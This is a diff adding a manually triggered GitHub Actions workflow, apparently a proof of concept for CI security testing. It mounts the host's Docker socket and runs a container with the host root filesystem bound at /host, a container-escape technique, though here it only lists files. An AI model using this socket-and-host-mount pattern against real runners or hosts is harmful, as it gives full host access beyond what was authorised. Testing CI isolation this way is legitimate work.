@@ -1,0 +1,24 @@
+name: Docker Socket PoC
+on:
+  workflow_dispatch:  # manual trigger
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    container:
+      image: gradle:8.6.0-jdk11-focal
+      options: --volume /var/run/docker.sock:/var/run/docker.sock
+    steps:
+      - name: Checkout code
+        uses: actions/checkout@v3
+
+      - name: Verify Docker access
+        run: |
+          echo "Checking host Docker access..."
+          docker ps || echo "Cannot access Docker"
+
+      - name: Attempt host access (simulation)
+        run: |
+          echo "Simulating Docker socket breakout..."
+          # This does NOT harm the runner; just lists containers
+          docker run --rm -v /:/host alpine ls /host || echo "Simulated breakout"
